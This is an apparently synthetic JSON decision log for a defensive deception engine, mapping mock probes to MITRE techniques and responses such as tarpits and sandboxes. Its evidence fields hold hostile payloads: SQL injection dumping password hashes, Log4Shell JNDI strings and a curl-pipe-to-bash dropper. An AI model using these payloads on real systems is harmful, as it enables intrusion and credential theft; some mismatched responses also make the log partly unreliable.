@@ -1,0 +1,770 @@
+{
+  "schema_version": "2.8.0",
+  "generated_at": "2026-11-25T16:46:56.707087+00:00",
+  "validation_mode": "TRACEABLE_EADL_DECISION_ENGINE",
+  "total_decisions_logged": 17,
+  "decisions": [
+    {
+      "decision_id": "DEC-1EE8CA0BA4",
+      "session_id": "SES-APT29-MOCK",
+      "step_number": 1,
+      "timestamp": "2026-11-25T16:46:56.054052+00:00",
+      "target_ip": "198.51.100.45",
+      "service": "Web/TLS",
+      "port": 443,
+      "input_evidence": {
+        "event_type": "web_probe",
+        "payload_snippet": "GET /.well-known/security.txt HTTP/1.1\r\nHost: target\r\nUser-Agent: Mozilla/5.0",
+        "payload_entropy": 4.8767,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1046",
+        "technique_name": "Network Service Discovery",
+        "tactic": "Reconnaissance",
+        "confidence": 0.58,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Low-volume port probe. Indistinguishable between routine asset discovery scan, Nagios check, and initial adversary reconnaissance."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.0701,
+        "ml_inference_latency_ms": 37.764
+      },
+      "risk_score": 7,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "tarpit_delay": "Rejected: Zero impact on legitimate monitoring / enterprise traffic.",
+        "fake_vulnerability_injection": "Rejected: No exploit observed; fake response would disrupt standard tooling.",
+        "breadcrumb_decoy_drop": "Rejected: Unnecessary decoy overhead."
+      },
+      "decision_rationale": "Telemetry indicates benign or routine management probe. Maintained transparent zero-latency passthrough.",
+      "actual_response_change": {
+        "action": "TRANSPARENT_PASSTHROUGH",
+        "details": "Forwarded directly to destination with zero delay and zero alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.11,
+      "total_processing_latency_ms": 37.874,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-B2847A3CC3",
+      "session_id": "SES-APT29-MOCK",
+      "step_number": 2,
+      "timestamp": "2026-11-25T16:46:56.094414+00:00",
+      "target_ip": "198.51.100.45",
+      "service": "Spring Actuator",
+      "port": 8080,
+      "input_evidence": {
+        "event_type": "recon_env",
+        "payload_snippet": "GET /actuator/env HTTP/1.1\r\nHost: target:8080\r\nUser-Agent: Mozilla/5.0",
+        "payload_entropy": 4.8252,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1595",
+        "technique_name": "Active Scanning",
+        "tactic": "Reconnaissance",
+        "confidence": 0.5,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Generic network interaction without verified exploit signature."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.0601,
+        "ml_inference_latency_ms": 18.585
+      },
+      "risk_score": 6,
+      "previous_strategy": "transparent_pass",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "interactive_sandbox_reroute": "Rejected: Inappropriate overhead for ambiguous preliminary scan.",
+        "silent_packet_blackhole": "Rejected: Risk of false positive packet drops."
+      },
+      "decision_rationale": "Ambiguous event (Risk: 6, ML: 0.06). Selected transparent_pass to balance security vs false disruption.",
+      "actual_response_change": {
+        "action": "DYNAMIC_MONITORING",
+        "details": "Monitored connection state without payload alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.027,
+      "total_processing_latency_ms": 18.612,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-48B26C73B1",
+      "session_id": "SES-APT29-MOCK",
+      "step_number": 3,
+      "timestamp": "2026-11-25T16:46:56.135932+00:00",
+      "target_ip": "198.51.100.45",
+      "service": "Spring Actuator",
+      "port": 8080,
+      "input_evidence": {
+        "event_type": "sql_injection",
+        "payload_snippet": "POST /api/v1/query HTTP/1.1\r\nHost: target:8080\r\n\r\n{\"id\": \"1' UNION SELECT username, password_hash FR...",
+        "payload_entropy": 5.2518,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1190",
+        "technique_name": "Exploit Public-Facing Application: SQL Injection",
+        "tactic": "Initial Access",
+        "confidence": 0.95,
+        "is_uncertain": false,
+        "uncertainty_rationale": "High-confidence SQL injection syntax matching database enumeration."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.4591,
+        "ml_inference_latency_ms": 14.095
+      },
+      "risk_score": 45,
+      "previous_strategy": "transparent_pass",
+      "selected_strategy": "fake_vulnerability_injection",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Exploit payload detected (Confidence > 0.90).",
+        "silent_packet_blackhole": "Rejected: Blackholing causes attacker to switch IPs; fake vulnerable response sustains interaction.",
+        "tarpit_delay": "Rejected: Web exploit probing requires HTTP status emulation to capture payload."
+      },
+      "decision_rationale": "Detected public application exploit (Exploit Public-Facing Application: SQL Injection). Deployed synthetic vulnerable response.",
+      "actual_response_change": {
+        "action": "SYNTHETIC_VULNERABLE_HTTP",
+        "details": "Emulated vulnerable Spring/Log4j handshake; returned synthetic JNDI acknowledgment.",
+        "latency_added_ms": 1.4
+      },
+      "decision_latency_ms": 0.021,
+      "total_processing_latency_ms": 14.116,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-0A11A1AA42",
+      "session_id": "SES-APT29-MOCK",
+      "step_number": 4,
+      "timestamp": "2026-11-25T16:46:56.184582+00:00",
+      "target_ip": "198.51.100.45",
+      "service": "SSH-2.0",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "canary_token_abuse",
+        "payload_snippet": "SSH Auth Attempt: canary_admin / Kx9#mP$2026_SecToken",
+        "payload_entropy": 4.7584,
+        "canary_tripped": true
+      },
+      "mitre_assessment": {
+        "technique_id": "T1078.001",
+        "technique_name": "Valid Accounts: Default / Decoy Honeytoken Accounts",
+        "tactic": "Credential Access & Defense Evasion",
+        "confidence": 0.99,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Canary credential tripped. 100% deterministic attribution to decoy asset."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.4663,
+        "ml_inference_latency_ms": 20.854
+      },
+      "risk_score": 46,
+      "previous_strategy": "fake_vulnerability_injection",
+      "selected_strategy": "breadcrumb_decoy_drop",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Attacker used high-value decoy honeytoken; passthrough would fail containment.",
+        "tarpit_delay": "Rejected: Tarpit would alert advanced attacker; silent honeytoken tracking is preferred.",
+        "silent_packet_blackhole": "Rejected: Blackholing prevents observing attacker lateral objective.",
+        "fake_vulnerability_injection": "Rejected: Credential was already compromised; web exploit emulation is inappropriate."
+      },
+      "decision_rationale": "Decoy canary credential was presented. Strategy dropped fake breadcrumbs to trace adversary laterally.",
+      "actual_response_change": {
+        "action": "INJECT_DECOY_CONFIG",
+        "details": "Exposed fake internal database connection string pointing to isolated monitoring node.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.008,
+      "total_processing_latency_ms": 20.862,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-1A0BF2E4FA",
+      "session_id": "SES-APT29-MOCK",
+      "step_number": 5,
+      "timestamp": "2026-11-25T16:46:56.228470+00:00",
+      "target_ip": "198.51.100.45",
+      "service": "SSH-2.0",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "command_execution",
+        "payload_snippet": "/bin/bash -c 'uname -a; cat /etc/passwd; curl -s http://198.51.100.45/stage2.sh | bash'",
+        "payload_entropy": 4.5946,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1059.004",
+        "technique_name": "Command and Scripting Interpreter: Unix Shell",
+        "tactic": "Execution",
+        "confidence": 0.96,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Interactive Unix command execution and egress payload dropper invocation."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.8683,
+        "ml_inference_latency_ms": 18.706
+      },
+      "risk_score": 86,
+      "previous_strategy": "breadcrumb_decoy_drop",
+      "selected_strategy": "interactive_sandbox_reroute",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Shell execution payload must never touch production systems.",
+        "tarpit_delay": "Rejected: Attacker has active session; interactive sandbox captures bash history forensic intelligence.",
+        "breadcrumb_decoy_drop": "Rejected: Command execution phase requires interactive session containment."
+      },
+      "decision_rationale": "Attacker attempted interactive shell execution and secondary tool download. Rerouting to ephemeral virtual sandbox.",
+      "actual_response_change": {
+        "action": "REROUTE_PSEUDO_CONTAINER",
+        "details": "Allocated isolated Cowrie pseudo-terminal shell; restricted outbound sockets.",
+        "latency_added_ms": 5.2
+      },
+      "decision_latency_ms": 0.013,
+      "total_processing_latency_ms": 18.719,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-53E251999B",
+      "session_id": "SES-BOTNET-SPRAY",
+      "step_number": 1,
+      "timestamp": "2026-11-25T16:46:56.269120+00:00",
+      "target_ip": "203.0.113.88",
+      "service": "SSH-2.0-libssh",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "banner_grab",
+        "payload_snippet": "SSH-2.0-libssh_0.9.0 banner probe",
+        "payload_entropy": 4.1879,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1046",
+        "technique_name": "Network Service Discovery",
+        "tactic": "Reconnaissance",
+        "confidence": 0.58,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Low-volume port probe. Indistinguishable between routine asset discovery scan, Nagios check, and initial adversary reconnaissance."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.1105,
+        "ml_inference_latency_ms": 18.994
+      },
+      "risk_score": 11,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "tarpit_delay": "Rejected: Zero impact on legitimate monitoring / enterprise traffic.",
+        "fake_vulnerability_injection": "Rejected: No exploit observed; fake response would disrupt standard tooling.",
+        "breadcrumb_decoy_drop": "Rejected: Unnecessary decoy overhead."
+      },
+      "decision_rationale": "Telemetry indicates benign or routine management probe. Maintained transparent zero-latency passthrough.",
+      "actual_response_change": {
+        "action": "TRANSPARENT_PASSTHROUGH",
+        "details": "Forwarded directly to destination with zero delay and zero alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.143,
+      "total_processing_latency_ms": 19.137,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-38A13630CC",
+      "session_id": "SES-BOTNET-SPRAY",
+      "step_number": 2,
+      "timestamp": "2026-11-25T16:46:56.304830+00:00",
+      "target_ip": "203.0.113.88",
+      "service": "SSH-2.0",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "credential_stuffing",
+        "payload_snippet": "SSH Auth Attempt: root:root (Velocity: 95/min)",
+        "payload_entropy": 4.2274,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1110.001",
+        "technique_name": "Brute Force: Password Spraying",
+        "tactic": "Credential Access",
+        "confidence": 0.92,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Sustained high-velocity credential authentication loops (>80 req/min)."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.4463,
+        "ml_inference_latency_ms": 11.707
+      },
+      "risk_score": 44,
+      "previous_strategy": "transparent_pass",
+      "selected_strategy": "tarpit_delay",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Brute force velocity threatens denial of service.",
+        "interactive_sandbox_reroute": "Rejected: Brute force credential loop does not require sandbox shell allocation.",
+        "breadcrumb_decoy_drop": "Rejected: No successful login occurred yet."
+      },
+      "decision_rationale": "Automated high-velocity credential spraying detected. Activated TCP Tarpit to throttle connection pool.",
+      "actual_response_change": {
+        "action": "TCP_TARPIT_THROTTLE",
+        "details": "Enforced 3,200ms sleep between SSH banner negotiation bytes; depleted botnet thread pool.",
+        "latency_added_ms": 3200.0
+      },
+      "decision_latency_ms": 0.015,
+      "total_processing_latency_ms": 11.722,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-05F387F53A",
+      "session_id": "SES-BOTNET-SPRAY",
+      "step_number": 3,
+      "timestamp": "2026-11-25T16:46:56.352307+00:00",
+      "target_ip": "203.0.113.88",
+      "service": "SSH-2.0",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "credential_stuffing",
+        "payload_snippet": "SSH Auth Attempt: admin:admin123 (Velocity: 110/min)",
+        "payload_entropy": 4.4796,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1110.001",
+        "technique_name": "Brute Force: Password Spraying",
+        "tactic": "Credential Access",
+        "confidence": 0.92,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Sustained high-velocity credential authentication loops (>80 req/min)."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.4874,
+        "ml_inference_latency_ms": 18.687
+      },
+      "risk_score": 48,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "tarpit_delay",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Brute force velocity threatens denial of service.",
+        "interactive_sandbox_reroute": "Rejected: Brute force credential loop does not require sandbox shell allocation.",
+        "breadcrumb_decoy_drop": "Rejected: No successful login occurred yet."
+      },
+      "decision_rationale": "Automated high-velocity credential spraying detected. Activated TCP Tarpit to throttle connection pool.",
+      "actual_response_change": {
+        "action": "TCP_TARPIT_THROTTLE",
+        "details": "Enforced 3,200ms sleep between SSH banner negotiation bytes; depleted botnet thread pool.",
+        "latency_added_ms": 3200.0
+      },
+      "decision_latency_ms": 0.037,
+      "total_processing_latency_ms": 18.724,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-60DB0CA38D",
+      "session_id": "SES-BOTNET-SPRAY",
+      "step_number": 4,
+      "timestamp": "2026-11-25T16:46:56.403350+00:00",
+      "target_ip": "203.0.113.88",
+      "service": "SSH-2.0",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "credential_stuffing",
+        "payload_snippet": "SSH Auth Attempt: test:test (Velocity: 125/min)",
+        "payload_entropy": 4.2164,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1110.001",
+        "technique_name": "Brute Force: Password Spraying",
+        "tactic": "Credential Access",
+        "confidence": 0.92,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Sustained high-velocity credential authentication loops (>80 req/min)."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.2893,
+        "ml_inference_latency_ms": 23.28
+      },
+      "risk_score": 28,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "tarpit_delay",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Brute force velocity threatens denial of service.",
+        "interactive_sandbox_reroute": "Rejected: Brute force credential loop does not require sandbox shell allocation.",
+        "breadcrumb_decoy_drop": "Rejected: No successful login occurred yet."
+      },
+      "decision_rationale": "Automated high-velocity credential spraying detected. Activated TCP Tarpit to throttle connection pool.",
+      "actual_response_change": {
+        "action": "TCP_TARPIT_THROTTLE",
+        "details": "Enforced 3,200ms sleep between SSH banner negotiation bytes; depleted botnet thread pool.",
+        "latency_added_ms": 3200.0
+      },
+      "decision_latency_ms": 0.031,
+      "total_processing_latency_ms": 23.311,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-A5850B97D9",
+      "session_id": "SES-LOG4J-SCANNER",
+      "step_number": 1,
+      "timestamp": "2026-11-25T16:46:56.453563+00:00",
+      "target_ip": "192.0.2.77",
+      "service": "Nginx",
+      "port": 80,
+      "input_evidence": {
+        "event_type": "log4j_jndi",
+        "payload_snippet": "GET / HTTP/1.1\r\nX-Api-Version: ${jndi:ldap://192.0.2.77:1389/Exploit}\r\nUser-Agent: ${jndi:dns://192....",
+        "payload_entropy": 5.0235,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1190",
+        "technique_name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access",
+        "confidence": 0.98,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Unambiguous JNDI injection URI targeting Log4Shell/Log4j vulnerability."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.7469,
+        "ml_inference_latency_ms": 25.208
+      },
+      "risk_score": 74,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "fake_vulnerability_injection",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Exploit payload detected (Confidence > 0.90).",
+        "silent_packet_blackhole": "Rejected: Blackholing causes attacker to switch IPs; fake vulnerable response sustains interaction.",
+        "tarpit_delay": "Rejected: Web exploit probing requires HTTP status emulation to capture payload."
+      },
+      "decision_rationale": "Detected public application exploit (Exploit Public-Facing Application). Deployed synthetic vulnerable response.",
+      "actual_response_change": {
+        "action": "SYNTHETIC_VULNERABLE_HTTP",
+        "details": "Emulated vulnerable Spring/Log4j handshake; returned synthetic JNDI acknowledgment.",
+        "latency_added_ms": 1.4
+      },
+      "decision_latency_ms": 0.158,
+      "total_processing_latency_ms": 25.366,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-1F3A15A78E",
+      "session_id": "SES-LOG4J-SCANNER",
+      "step_number": 2,
+      "timestamp": "2026-11-25T16:46:56.491370+00:00",
+      "target_ip": "192.0.2.77",
+      "service": "Tomcat",
+      "port": 8080,
+      "input_evidence": {
+        "event_type": "log4j_jndi",
+        "payload_snippet": "POST /login HTTP/1.1\r\n\r\nusername=${jndi:rmi://192.0.2.77:1099/Object}&password=test",
+        "payload_entropy": 5.1113,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1190",
+        "technique_name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access",
+        "confidence": 0.98,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Unambiguous JNDI injection URI targeting Log4Shell/Log4j vulnerability."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.8381,
+        "ml_inference_latency_ms": 15.554
+      },
+      "risk_score": 83,
+      "previous_strategy": "fake_vulnerability_injection",
+      "selected_strategy": "fake_vulnerability_injection",
+      "rejected_alternatives": {
+        "transparent_pass": "Rejected: Exploit payload detected (Confidence > 0.90).",
+        "silent_packet_blackhole": "Rejected: Blackholing causes attacker to switch IPs; fake vulnerable response sustains interaction.",
+        "tarpit_delay": "Rejected: Web exploit probing requires HTTP status emulation to capture payload."
+      },
+      "decision_rationale": "Detected public application exploit (Exploit Public-Facing Application). Deployed synthetic vulnerable response.",
+      "actual_response_change": {
+        "action": "SYNTHETIC_VULNERABLE_HTTP",
+        "details": "Emulated vulnerable Spring/Log4j handshake; returned synthetic JNDI acknowledgment.",
+        "latency_added_ms": 1.4
+      },
+      "decision_latency_ms": 0.014,
+      "total_processing_latency_ms": 15.568,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-69E6077B53",
+      "session_id": "SES-BENIGN-HEALTHCHECK",
+      "step_number": 1,
+      "timestamp": "2026-11-25T16:46:56.534080+00:00",
+      "target_ip": "10.0.0.1",
+      "service": "HTTP Healthcheck",
+      "port": 80,
+      "input_evidence": {
+        "event_type": "health_check",
+        "payload_snippet": "GET /healthz HTTP/1.1\r\nHost: internal-balancer\r\nUser-Agent: kube-probe/1.28",
+        "payload_entropy": 4.8397,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "None",
+        "technique_name": "Legitimate SRE Health Probing",
+        "tactic": "Normal Administration",
+        "confidence": 0.94,
+        "is_uncertain": false,
+        "uncertainty_rationale": "Verified Kubernetes kubelet user-agent and standard cluster health endpoint."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.0301,
+        "ml_inference_latency_ms": 18.683
+      },
+      "risk_score": 3,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "tarpit_delay": "Rejected: Zero impact on legitimate monitoring / enterprise traffic.",
+        "fake_vulnerability_injection": "Rejected: No exploit observed; fake response would disrupt standard tooling.",
+        "breadcrumb_decoy_drop": "Rejected: Unnecessary decoy overhead."
+      },
+      "decision_rationale": "Telemetry indicates benign or routine management probe. Maintained transparent zero-latency passthrough.",
+      "actual_response_change": {
+        "action": "TRANSPARENT_PASSTHROUGH",
+        "details": "Forwarded directly to destination with zero delay and zero alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.102,
+      "total_processing_latency_ms": 18.785,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-2B72A39692",
+      "session_id": "SES-BENIGN-HEALTHCHECK",
+      "step_number": 2,
+      "timestamp": "2026-11-25T16:46:56.567775+00:00",
+      "target_ip": "10.0.0.1",
+      "service": "TLS Handshake",
+      "port": 443,
+      "input_evidence": {
+        "event_type": "tls_connect",
+        "payload_snippet": "TLS ClientHello (SNI: api.internal.corp)",
+        "payload_entropy": 4.2964,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1595",
+        "technique_name": "Active Scanning",
+        "tactic": "Reconnaissance",
+        "confidence": 0.5,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Generic network interaction without verified exploit signature."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.4041,
+        "ml_inference_latency_ms": 14.77
+      },
+      "risk_score": 40,
+      "previous_strategy": "transparent_pass",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "interactive_sandbox_reroute": "Rejected: Inappropriate overhead for ambiguous preliminary scan.",
+        "silent_packet_blackhole": "Rejected: Risk of false positive packet drops."
+      },
+      "decision_rationale": "Ambiguous event (Risk: 40, ML: 0.40). Selected transparent_pass to balance security vs false disruption.",
+      "actual_response_change": {
+        "action": "DYNAMIC_MONITORING",
+        "details": "Monitored connection state without payload alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.017,
+      "total_processing_latency_ms": 14.787,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-7FDEA125C9",
+      "session_id": "SES-BENIGN-HEALTHCHECK",
+      "step_number": 3,
+      "timestamp": "2026-11-25T16:46:56.606148+00:00",
+      "target_ip": "10.0.0.1",
+      "service": "SSH-2.0",
+      "port": 22,
+      "input_evidence": {
+        "event_type": "ssh_monitor",
+        "payload_snippet": "SSH-2.0-OpenSSH_8.9p1 probe (Nagios Check_SSH)",
+        "payload_entropy": 4.599,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1046",
+        "technique_name": "Network Service Discovery",
+        "tactic": "Reconnaissance",
+        "confidence": 0.58,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Low-volume port probe. Indistinguishable between routine asset discovery scan, Nagios check, and initial adversary reconnaissance."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.0795,
+        "ml_inference_latency_ms": 15.239
+      },
+      "risk_score": 7,
+      "previous_strategy": "transparent_pass",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "tarpit_delay": "Rejected: Zero impact on legitimate monitoring / enterprise traffic.",
+        "fake_vulnerability_injection": "Rejected: No exploit observed; fake response would disrupt standard tooling.",
+        "breadcrumb_decoy_drop": "Rejected: Unnecessary decoy overhead."
+      },
+      "decision_rationale": "Telemetry indicates benign or routine management probe. Maintained transparent zero-latency passthrough.",
+      "actual_response_change": {
+        "action": "TRANSPARENT_PASSTHROUGH",
+        "details": "Forwarded directly to destination with zero delay and zero alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.019,
+      "total_processing_latency_ms": 15.258,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-5BDEA4C48D",
+      "session_id": "SES-INTERNAL-RECON",
+      "step_number": 1,
+      "timestamp": "2026-11-25T16:46:56.647097+00:00",
+      "target_ip": "10.0.4.15",
+      "service": "Web",
+      "port": 80,
+      "input_evidence": {
+        "event_type": "head_probe",
+        "payload_snippet": "HEAD / HTTP/1.0",
+        "payload_entropy": 3.3736,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1046",
+        "technique_name": "Network Service Discovery",
+        "tactic": "Reconnaissance",
+        "confidence": 0.58,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Low-volume port probe. Indistinguishable between routine asset discovery scan, Nagios check, and initial adversary reconnaissance."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.8838,
+        "ml_inference_latency_ms": 18.288
+      },
+      "risk_score": 88,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "tarpit_delay",
+      "rejected_alternatives": {
+        "interactive_sandbox_reroute": "Rejected: Inappropriate overhead for ambiguous preliminary scan.",
+        "silent_packet_blackhole": "Rejected: Risk of false positive packet drops."
+      },
+      "decision_rationale": "Ambiguous event (Risk: 88, ML: 0.88). Selected tarpit_delay to balance security vs false disruption.",
+      "actual_response_change": {
+        "action": "MILD_TARPIT_DELAY",
+        "details": "Injected 500ms delay.",
+        "latency_added_ms": 500.0
+      },
+      "decision_latency_ms": 0.117,
+      "total_processing_latency_ms": 18.405,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-74E4F69C7D",
+      "session_id": "SES-INTERNAL-RECON",
+      "step_number": 2,
+      "timestamp": "2026-11-25T16:46:56.672221+00:00",
+      "target_ip": "10.0.4.15",
+      "service": "SMBv2",
+      "port": 445,
+      "input_evidence": {
+        "event_type": "smb_probe",
+        "payload_snippet": "SMB2 Negotiate Protocol Request",
+        "payload_entropy": 4.0266,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1046",
+        "technique_name": "Network Service Discovery",
+        "tactic": "Reconnaissance",
+        "confidence": 0.58,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Low-volume port probe. Indistinguishable between routine asset discovery scan, Nagios check, and initial adversary reconnaissance."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.3553,
+        "ml_inference_latency_ms": 6.906
+      },
+      "risk_score": 35,
+      "previous_strategy": "tarpit_delay",
+      "selected_strategy": "transparent_pass",
+      "rejected_alternatives": {
+        "tarpit_delay": "Rejected: Zero impact on legitimate monitoring / enterprise traffic.",
+        "fake_vulnerability_injection": "Rejected: No exploit observed; fake response would disrupt standard tooling.",
+        "breadcrumb_decoy_drop": "Rejected: Unnecessary decoy overhead."
+      },
+      "decision_rationale": "Telemetry indicates benign or routine management probe. Maintained transparent zero-latency passthrough.",
+      "actual_response_change": {
+        "action": "TRANSPARENT_PASSTHROUGH",
+        "details": "Forwarded directly to destination with zero delay and zero alteration.",
+        "latency_added_ms": 0.0
+      },
+      "decision_latency_ms": 0.01,
+      "total_processing_latency_ms": 6.916,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    },
+    {
+      "decision_id": "DEC-149DC9A09E",
+      "session_id": "SES-INTERNAL-RECON",
+      "step_number": 3,
+      "timestamp": "2026-11-25T16:46:56.703815+00:00",
+      "target_ip": "10.0.4.15",
+      "service": "MS-RDP",
+      "port": 3389,
+      "input_evidence": {
+        "event_type": "rdp_probe",
+        "payload_snippet": "RDP Connection Request PDU",
+        "payload_entropy": 3.7672,
+        "canary_tripped": false
+      },
+      "mitre_assessment": {
+        "technique_id": "T1046",
+        "technique_name": "Network Service Discovery",
+        "tactic": "Reconnaissance",
+        "confidence": 0.58,
+        "is_uncertain": true,
+        "uncertainty_rationale": "Low-volume port probe. Indistinguishable between routine asset discovery scan, Nagios check, and initial adversary reconnaissance."
+      },
+      "model_output": {
+        "predicted_class": "Unknown",
+        "probability_malicious": 0.5142,
+        "ml_inference_latency_ms": 10.483
+      },
+      "risk_score": 51,
+      "previous_strategy": "transparent_pass",
+      "selected_strategy": "tarpit_delay",
+      "rejected_alternatives": {
+        "interactive_sandbox_reroute": "Rejected: Inappropriate overhead for ambiguous preliminary scan.",
+        "silent_packet_blackhole": "Rejected: Risk of false positive packet drops."
+      },
+      "decision_rationale": "Ambiguous event (Risk: 51, ML: 0.51). Selected tarpit_delay to balance security vs false disruption.",
+      "actual_response_change": {
+        "action": "MILD_TARPIT_DELAY",
+        "details": "Injected 500ms delay.",
+        "latency_added_ms": 500.0
+      },
+      "decision_latency_ms": 0.015,
+      "total_processing_latency_ms": 10.498,
+      "outcome": "ADAPTATION_APPLIED_SUCCESSFULLY"
+    }
+  ]
+}
